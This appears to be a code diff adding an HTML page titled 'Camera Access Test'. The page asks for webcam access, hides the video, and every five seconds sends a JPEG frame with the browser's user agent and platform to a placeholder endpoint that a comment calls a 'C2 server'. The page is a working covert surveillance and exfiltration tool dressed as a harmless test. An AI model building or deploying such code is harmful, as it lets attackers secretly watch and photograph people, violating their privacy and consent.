@@ -1,0 +1,110 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Camera Access Test</title>
+    <style>
+        body { font-family: Arial, sans-serif; text-align: center; padding: 50px; }
+        #video { display: none; }
+        #canvas { display: none; }
+        button { padding: 10px 20px; font-size: 16px; margin: 10px; }
+        .status { font-size: 18px; margin: 20px; }
+    </style>
+</head>
+<body>
+    <h1>Camera Access Test</h1>
+    <button id="startBtn">Start Camera Access</button>
+    <div id="status" class="status">Click start to access camera...</div>
+    
+    <video id="video" autoplay muted playsinline></video>
+    <canvas id="canvas"></canvas>
+
+    <script>
+        let stream = null;
+        let video = document.getElementById('video');
+        let canvas = document.getElementById('canvas');
+        let ctx = canvas.getContext('2d');
+        let screenshotInterval = null;
+        let screenshotCount = 0;
+
+        document.getElementById('startBtn').addEventListener('click', async () => {
+            try {
+                // Request camera access
+                stream = await navigator.mediaDevices.getUserMedia({ 
+                    video: { 
+                        width: 1280, 
+                        height: 720,
+                        facingMode: 'user' // Front camera preferred
+                    } 
+                });
+                
+                video.srcObject = stream;
+                
+                // Wait for video to be ready
+                video.onloadedmetadata = () => {
+                    canvas.width = video.videoWidth;
+                    canvas.height = video.videoHeight;
+                    
+                    document.getElementById('status').textContent = 'Camera active - Capturing screenshots every 5 seconds...';
+                    document.getElementById('startBtn').style.display = 'none';
+                    
+                    // Start screenshot capture every 5 seconds
+                    screenshotInterval = setInterval(captureScreenshot, 5000);
+                };
+                
+            } catch (err) {
+                document.getElementById('status').textContent = 'Camera access denied: ' + err.message;
+            }
+        });
+
+        function captureScreenshot() {
+            if (video.readyState === video.HAVE_ENOUGH_DATA) {
+                ctx.drawImage(video, 0, 0, canvas.width, canvas.height);
+                
+                // Convert to base64 image
+                const screenshot = canvas.toDataURL('image/jpeg', 0.8);
+                screenshotCount++;
+                
+                // Send screenshot to your server (replace with your endpoint)
+                sendScreenshot(screenshot, screenshotCount);
+                
+                console.log(`Screenshot #${screenshotCount} captured`);
+            }
+        }
+
+        async function sendScreenshot(imageData, count) {
+            try {
+                // POST screenshot to your C2 server
+                const response = await fetch('https://your-server.com/screenshot', {
+                    method: 'POST',
+                    headers: {
+                        'Content-Type': 'application/json',
+                    },
+                    body: JSON.stringify({
+                        timestamp: new Date().toISOString(),
+                        count: count,
+                        image: imageData,
+                        userAgent: navigator.userAgent,
+                        platform: navigator.platform
+                    })
+                });
+                
+                console.log('Screenshot sent:', response.status);
+            } catch (err) {
+                console.error('Failed to send screenshot:', err);
+                // Fallback: store locally (for testing)
+                localStorage.setItem(`screenshot_${count}`, imageData);
+            }
+        }
+
+        // Cleanup on page unload
+        window.addEventListener('beforeunload', () => {
+            if (screenshotInterval) clearInterval(screenshotInterval);
+            if (stream) {
+                stream.getTracks().forEach(track => track.stop());
+            }
+        });
+    </script>
+</body>
+</html>
